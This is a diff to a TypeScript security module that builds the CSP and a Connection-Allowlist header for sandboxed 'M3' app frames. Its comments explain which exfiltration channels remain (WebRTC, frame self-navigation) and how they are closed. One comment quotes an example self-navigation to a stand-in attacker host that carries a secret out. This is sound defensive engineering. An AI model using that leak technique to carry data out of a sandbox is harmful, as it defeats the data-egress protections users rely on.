@@ -18,10 +18,33 @@
  * exfil (`img-src`/`media-src`/`font-src`), native form POST (`form-action`),
  * and nested-frame GETs (`frame-src`).
  *
- * WHAT IT DOES NOT CONTAIN (booked, do NOT claim closed — §G1a / TRUST_MODES §6,
- * finding C1): frame **self-navigation** (`location = "https://attacker/?d=x"`)
- * is not CSP-blockable (`navigate-to` was dropped from CSP3). One-shot,
- * host-observable, carries a short secret. That is the browser-parity floor.
+ * WHAT THE CSP DOES NOT CONTAIN (§G1a / TRUST_MODES §6):
+ *  - **WebRTC**. `connect-src` does not govern it, and Chromium 159 ignores
+ *    `webrtc 'block'`, so that directive would only look like protection.
+ *  - frame **self-navigation** (`location = "https://attacker/?d=x"`, finding
+ *    C1): `navigate-to` was dropped from CSP3.
+ *
+ * WHAT CLOSES THOSE TWO, AND WHERE:
+ *  - the `Connection-Allowlist` response header (`buildM3ConnectionAllowlist`)
+ *    stops both, on every document of the hardened origin and on the `blob:`,
+ *    `data:` and `srcdoc` pages they open. Chromium has it from version 152. No
+ *    other browser is known to have it, and there self-navigation stays open as
+ *    the browser-parity floor.
+ *  - the header doesn't cover the addresses it lists. The frame may move to one, or
+ *    through its redirect to any other address, and a page there has none of these
+ *    policies. Only the `frame-src` of the page that embeds the frame can refuse
+ *    that. So a host must never list an address of `M3_CONNECT_SOURCES` in its
+ *    `frame-src` or `child-src`, nor a wildcard that covers one.
+ *  - the stub in `m3.html` replaces `RTCPeerConnection` so that an app gets an
+ *    error that names the reason. On its own it is not a boundary: a `blob:` page
+ *    or a `srcdoc` child frame has a fresh constructor.
+ *  - in the built `m3.html`, `scripts/harden-m3-document.mjs` narrows `script-src`
+ *    to this build's own scripts, so such a page can't run the app's script. With
+ *    the stub, that closes WebRTC in a browser without the header. The page may
+ *    still load the bundler, which refuses to start there (`servedDocumentGuard.ts`).
+ *
+ * The header has no `<meta>` form, and a dev server serves `src/m3.html` as it is.
+ * So `local.immediately.run` has the stub, but neither of the other two.
  *
  * ### The `connect-src 'none'` deviation (the R3-234 architectural finding)
  *
@@ -62,6 +85,9 @@
  * reading the constants out of the modules themselves rather than restating
  * them, so a changed CDN root fails the suite instead of silently breaking
  * every M3 app in production.
+ *
+ * A new host here must also stay out of the host page's `frame-src`: see "What
+ * closes those two" above.
  */
 export const M3_CONNECT_SOURCES: readonly string[] = [
   // This document's own origin: the error overlay re-fetches sources and source
@@ -94,10 +120,12 @@ export const M3_CONNECT_SOURCES: readonly string[] = [
  *
  * `default-src 'none'` is the §G1a baseline; every directive below it exists
  * because the *bundler* — not the app — needs it. Note that `script-src` is
- * deliberately permissive (`'unsafe-eval'` for evaluating the app's transpiled
- * modules, `'unsafe-inline'` for parcel's emitted import map): this policy is an
- * **egress** control, not a code-execution control. An M3 app is supposed to run
- * its own code; §G1a's promise is that it cannot ship what it sees anywhere.
+ * permissive here (`'unsafe-eval'` for evaluating the app's transpiled modules,
+ * `'unsafe-inline'` for parcel's emitted import map): this policy is an **egress**
+ * control, not a code-execution control. An M3 app is supposed to run its own code;
+ * §G1a's promise is that it cannot ship what it sees anywhere. The hosting header
+ * keeps this list, because the import map changes with every build. The `<meta>` of
+ * the built document replaces it with a stricter one.
  */
 export const M3_CSP_DIRECTIVES: ReadonlyArray<readonly [string, readonly string[]]> = [
   ['default-src', ["'none'"]],
@@ -118,6 +146,33 @@ export const M3_CSP_DIRECTIVES: ReadonlyArray<readonly [string, readonly string[
 /** The serialized policy, as it appears in `m3.html` and in the prod header. */
 export const buildM3Csp = (): string =>
   M3_CSP_DIRECTIVES.map(([name, sources]) => `${name} ${sources.join(' ')}`).join('; ');
+
+/** One `M3_CONNECT_SOURCES` entry as a `Connection-Allowlist` item, or null if it needs none. */
+const toAllowlistItem = (source: string): string | null => {
+  if (source === "'self'") return 'response-origin';
+  // Neither leaves the browser, and both keep working without an entry.
+  if (source === 'blob:' || source === 'data:') return null;
+  // An item is a URL pattern, where a CSP source is a prefix.
+  if (source.startsWith('https://')) return `"${source}*"`;
+  throw new Error(`no Connection-Allowlist form for the connect-src source ${source}`);
+};
+
+/**
+ * The `Connection-Allowlist` header of the M3 documents: the addresses of
+ * `connect-src`, for every kind of connection the frame can open, WebRTC and
+ * navigation included.
+ *
+ * - `redirects=allow`: the default refuses every redirect, even to a listed
+ *   address, and esm.sh and unpkg redirect version ranges. For a fetch, CSP still
+ *   refuses a redirect to an address that is not listed. For a navigation, only the
+ *   embedding page's `frame-src` does.
+ * - `webrtc` is not mentioned, because the default blocks it and `webrtc=allow`
+ *   reopens the leak.
+ */
+export const buildM3ConnectionAllowlist = (sources: readonly string[] = M3_CONNECT_SOURCES): string => {
+  const items = sources.map(toAllowlistItem).filter((item) => item !== null);
+  return `(${items.join(' ')});redirects=allow`;
+};
 
 /**
  * The `Permissions-Policy` served alongside the M3 document (prod header only —
